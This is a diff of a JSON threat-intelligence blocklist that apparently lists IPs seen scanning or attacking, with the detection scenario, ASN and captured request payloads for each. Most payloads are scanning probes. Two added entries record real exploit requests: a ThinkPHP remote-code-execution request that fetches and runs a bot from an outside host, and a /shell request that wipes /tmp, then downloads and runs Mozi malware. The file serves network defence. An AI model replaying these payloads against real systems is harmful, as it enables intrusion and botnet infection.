@@ -1,215 +1,13 @@
 {
-  "generated_at": "2026-12-22T01:00:00Z",
+  "generated_at": "2026-12-22T13:00:00Z",
   "ttl_days": 7,
   "scope": "all",
   "counts": {
     "total": 183,
-    "v4": 178,
-    "v6": 5
+    "v4": 177,
+    "v6": 6
   },
   "items": [
-    {
-      "ip": "66.132.172.212",
-      "family": "v4",
-      "first_seen": "2026-12-15T11:00:00Z",
-      "last_seen": "2026-12-15T11:00:00Z",
-      "scenarios": [
-        "crowdsec/http-bad-user-agent"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "398324",
-      "asn_name": "CENSYS-ARIN-01 - Censys, Inc.",
-      "asn_prefix": "66.132.172.0/24",
-      "payloads": [
-        "GET /",
-        "GET /debug/pprof/"
-      ]
-    },
-    {
-      "ip": "167.172.126.237",
-      "family": "v4",
-      "first_seen": "2026-12-15T10:00:00Z",
-      "last_seen": "2026-12-15T10:00:00Z",
-      "scenarios": [
-        "crowdsec/http-technology-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "14061",
-      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
-      "asn_prefix": "167.172.112.0/20",
-      "payloads": [
-        "GET /sonicui/7/sslvpn-portal/"
-      ]
-    },
-    {
-      "ip": "20.118.211.122",
-      "family": "v4",
-      "first_seen": "2026-12-15T06:00:00Z",
-      "last_seen": "2026-12-15T06:00:00Z",
-      "scenarios": [
-        "crowdsec/http-cve-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "8075",
-      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
-      "asn_prefix": "20.64.0.0/10",
-      "tags": [
-        "mwl:cloud=\"azure\""
-      ],
-      "payloads": [
-        "GET /developmentserver/metadatauploader"
-      ]
-    },
-    {
-      "ip": "46.151.178.14",
-      "family": "v4",
-      "first_seen": "2026-12-15T01:00:00Z",
-      "last_seen": "2026-12-15T01:00:00Z",
-      "scenarios": [
-        "crowdsec/http-technology-probing"
-      ],
-      "sources": [
-        "crowdsec"
-      ],
-      "asn": "211443",
-      "asn_name": "SINOWORLDWIDE SINO WORLDWIDE TRADING LIMITED",
-      "asn_prefix": "46.151.178.0/24",
-      "payloads": [
-        "GET /ews/exchange.asmx"
-      ]
-    },
-    {
-      "ip": "170.64.184.183",
-      "family": "v4",
-      "first_seen": "2026-12-15T11:00:00Z",
-      "last_seen": "2026-12-15T11:00:00Z",
-      "scenarios": [
-        "suricata/ET EXPLOIT Cisco ASA/Firepower Unauthenticated File Read (CVE-2020-3452) M2"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "14061",
-      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
-      "asn_prefix": "170.64.128.0/18",
-      "payloads": [
-        "GET /+CSCOT+/oem-customization?app=AnyConnect&type=oem&platform=..&resource-type=..&name=%2BCSCOE%2B/portal_inc.lua"
-      ]
-    },
-    {
-      "ip": "5.181.86.179",
-      "family": "v4",
-      "first_seen": "2026-12-15T08:00:00Z",
-      "last_seen": "2026-12-15T08:00:00Z",
-      "scenarios": [
-        "suricata/ET SCAN MS Terminal Server Traffic on Non-standard Port"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "211632",
-      "asn_name": "ORG-ISI14-RIPE Internet Solutions & Innovations LTD.",
-      "asn_prefix": "5.181.86.0/24"
-    },
-    {
-      "ip": "35.210.178.57",
-      "family": "v4",
-      "first_seen": "2026-12-15T06:00:00Z",
-      "last_seen": "2026-12-15T06:00:00Z",
-      "scenarios": [
-        "suricata/ET COMPROMISED Known Compromised or Hostile Host Traffic group 39"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "43515",
-      "asn_name": "YOUTUBE Google Ireland Limited",
-      "asn_prefix": "35.210.0.0/16",
-      "tags": [
-        "mwl:cloud=\"gcp\""
-      ]
-    },
-    {
-      "ip": "35.210.107.114",
-      "family": "v4",
-      "first_seen": "2026-12-15T05:00:00Z",
-      "last_seen": "2026-12-15T05:00:00Z",
-      "scenarios": [
-        "suricata/ET COMPROMISED Known Compromised or Hostile Host Traffic group 38"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "43515",
-      "asn_name": "YOUTUBE Google Ireland Limited",
-      "asn_prefix": "35.210.0.0/16",
-      "tags": [
-        "mwl:cloud=\"gcp\""
-      ]
-    },
-    {
-      "ip": "170.64.130.197",
-      "family": "v4",
-      "first_seen": "2026-12-15T03:00:00Z",
-      "last_seen": "2026-12-15T03:00:00Z",
-      "scenarios": [
-        "suricata/ET SCAN Zmap User-Agent (Inbound)"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "14061",
-      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
-      "asn_prefix": "170.64.128.0/18",
-      "payloads": [
-        "GET /"
-      ]
-    },
-    {
-      "ip": "20.65.178.146",
-      "family": "v4",
-      "first_seen": "2026-12-15T02:00:00Z",
-      "last_seen": "2026-12-15T02:00:00Z",
-      "scenarios": [
-        "suricata/ET SCAN Zmap User-Agent (Inbound)"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "8075",
-      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
-      "asn_prefix": "20.64.0.0/10",
-      "tags": [
-        "mwl:cloud=\"azure\""
-      ],
-      "payloads": [
-        "GET /developmentserver/metadatauploader"
-      ]
-    },
-    {
-      "ip": "210.79.141.94",
-      "family": "v4",
-      "first_seen": "2026-12-15T12:00:00Z",
-      "last_seen": "2026-12-15T12:00:00Z",
-      "scenarios": [
-        "suricata/ET SCAN Laravel Debug Mode Information Disclosure Probe Inbound"
-      ],
-      "sources": [
-        "suricata"
-      ],
-      "asn": "152048",
-      "asn_name": "IDNIC-RIDHONET-AS-ID - PT Reueus Sumber Data",
-      "asn_prefix": "210.79.141.0/24",
-      "payloads": [
-        "POST /"
-      ]
-    },
     {
       "ip": "89.150.45.39",
       "family": "v4",
@@ -3093,6 +2891,7 @@
         "suricata"
       ],
       "asn": "7922",
+      "asn_name": "COMCAST-7922 - Comcast Cable Communications, LLC",
       "asn_prefix": "76.96.0.0/11",
       "payloads": [
         "GET /identity"
@@ -3452,6 +3251,7 @@
         "suricata"
       ],
       "asn": "131596",
+      "asn_name": "TBCOM-NET - TBC",
       "asn_prefix": "116.241.14.0/23",
       "payloads": [
         "POST /cgi-bin/ViewLog.asp"
@@ -3662,6 +3462,216 @@
       "asn_prefix": "36.156.0.0/16",
       "payloads": [
         "POST /cgi-bin/ViewLog.asp"
+      ]
+    },
+    {
+      "ip": "66.132.224.231",
+      "family": "v4",
+      "first_seen": "2026-12-22T07:00:00Z",
+      "last_seen": "2026-12-22T07:00:00Z",
+      "scenarios": [
+        "crowdsec/http-bad-user-agent"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "398324",
+      "asn_name": "CENSYS-ARIN-01 - Censys, Inc.",
+      "asn_prefix": "66.132.224.0/24",
+      "payloads": [
+        "GET /debug/pprof/",
+        "GET /wiki"
+      ]
+    },
+    {
+      "ip": "66.132.224.236",
+      "family": "v4",
+      "first_seen": "2026-12-22T07:00:00Z",
+      "last_seen": "2026-12-22T07:00:00Z",
+      "scenarios": [
+        "crowdsec/http-bad-user-agent",
+        "suricata/ET WEB_SERVER WEB-PHP phpinfo access"
+      ],
+      "sources": [
+        "crowdsec",
+        "suricata"
+      ],
+      "asn": "398324",
+      "asn_name": "CENSYS-ARIN-01 - Censys, Inc.",
+      "asn_prefix": "66.132.224.0/24",
+      "payloads": [
+        "GET /debug/pprof/",
+        "GET /metrics",
+        "GET /phpinfo.php"
+      ]
+    },
+    {
+      "ip": "172.206.227.239",
+      "family": "v4",
+      "first_seen": "2026-12-22T05:00:00Z",
+      "last_seen": "2026-12-22T05:00:00Z",
+      "scenarios": [
+        "crowdsec/http-technology-probing"
+      ],
+      "sources": [
+        "crowdsec"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "172.200.0.0/13",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ],
+      "payloads": [
+        "GET /owa/auth/logon.aspx"
+      ]
+    },
+    {
+      "ip": "20.169.91.41",
+      "family": "v4",
+      "first_seen": "2026-12-22T07:00:00Z",
+      "last_seen": "2026-12-22T07:00:00Z",
+      "scenarios": [
+        "suricata/SURICATA HTTP unable to match response to request"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "20.160.0.0/12",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ]
+    },
+    {
+      "ip": "2a06:4880:0000:0000:0000:0000:0000:0011",
+      "family": "v6",
+      "first_seen": "2026-12-22T05:00:00Z",
+      "last_seen": "2026-12-22T05:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN Suspicious inbound to MSSQL port 1433"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "211298",
+      "asn_name": "DRIFTNET Driftnet Ltd",
+      "asn_prefix": "2a06:4880::/32"
+    },
+    {
+      "ip": "172.71.172.142",
+      "family": "v4",
+      "first_seen": "2026-12-22T05:00:00Z",
+      "last_seen": "2026-12-22T05:00:00Z",
+      "scenarios": [
+        "suricata/ET HUNTING X-Forward-For Header Set to localhost"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "13335",
+      "asn_name": "CLOUDFLARENET - Cloudflare, Inc.",
+      "asn_prefix": "172.71.172.0/24",
+      "tags": [
+        "mwl:cdn=\"cloudflare\""
+      ],
+      "payloads": [
+        "GET /.git/HEAD"
+      ]
+    },
+    {
+      "ip": "172.71.172.156",
+      "family": "v4",
+      "first_seen": "2026-12-22T05:00:00Z",
+      "last_seen": "2026-12-22T05:00:00Z",
+      "scenarios": [
+        "suricata/ET HUNTING X-Forward-For Header Set to localhost"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "13335",
+      "asn_name": "CLOUDFLARENET - Cloudflare, Inc.",
+      "asn_prefix": "172.71.172.0/24",
+      "tags": [
+        "mwl:cdn=\"cloudflare\""
+      ],
+      "payloads": [
+        "GET /.git/config"
+      ]
+    },
+    {
+      "ip": "35.210.254.127",
+      "family": "v4",
+      "first_seen": "2026-12-22T03:00:00Z",
+      "last_seen": "2026-12-22T03:00:00Z",
+      "scenarios": [
+        "suricata/ET COMPROMISED Known Compromised or Hostile Host Traffic group 42"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "15169",
+      "asn_name": "GOOGLE - Google LLC",
+      "asn_prefix": "35.210.0.0/16",
+      "tags": [
+        "mwl:cloud=\"gcp\""
+      ]
+    },
+    {
+      "ip": "35.210.172.21",
+      "family": "v4",
+      "first_seen": "2026-12-22T03:00:00Z",
+      "last_seen": "2026-12-22T03:00:00Z",
+      "scenarios": [
+        "suricata/ET COMPROMISED Known Compromised or Hostile Host Traffic group 40"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "15169",
+      "asn_name": "GOOGLE - Google LLC",
+      "asn_prefix": "35.210.0.0/16",
+      "tags": [
+        "mwl:cloud=\"gcp\""
+      ]
+    },
+    {
+      "ip": "36.213.149.86",
+      "family": "v4",
+      "first_seen": "2026-12-22T01:00:00Z",
+      "last_seen": "2026-12-22T01:00:00Z",
+      "scenarios": [
+        "suricata/SURICATA HTTP URI terminated by non-compliant character"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "56046",
+      "asn_name": "CMNET-Jiangsu-AP - China Mobile communications corporation",
+      "asn_prefix": "36.213.149.0/24",
+      "payloads": [
+        "POST /cgi-bin/ViewLog.asp",
+        "GET /index.php?s=/index/\think\u0007pp/invokefunction&function=call_user_func_array&vars[0]=shell_exec&vars[1][]= 'wget http://net.zongkun.cc/hTmCOuzqy8ZuO75HEw6nZD9CSYum8PFOPCoPB2fykkWSL5qhmBUOMzlniInH2rCf -O /tmp/.YBot; chmod 777 /tmp/.YBot; /tmp/.YBot thinkphp.selfrep'"
+      ]
+    },
+    {
+      "ip": "101.53.225.32",
+      "family": "v4",
+      "first_seen": "2026-12-22T11:00:00Z",
+      "last_seen": "2026-12-22T11:00:00Z",
+      "scenarios": [
+        "suricata/ET HUNTING Suspicious Chmod Usage in URI (Inbound)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "9541",
+      "asn_name": "CYBERNET-AP - Cyber Internet Services (Pvt) Ltd.",
+      "asn_prefix": "101.53.225.0/24",
+      "payloads": [
+        "GET /shell?cd+/tmp;rm+-rf+*;wget+http://192.168.1.1:8088/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws"
       ]
     }
   ]
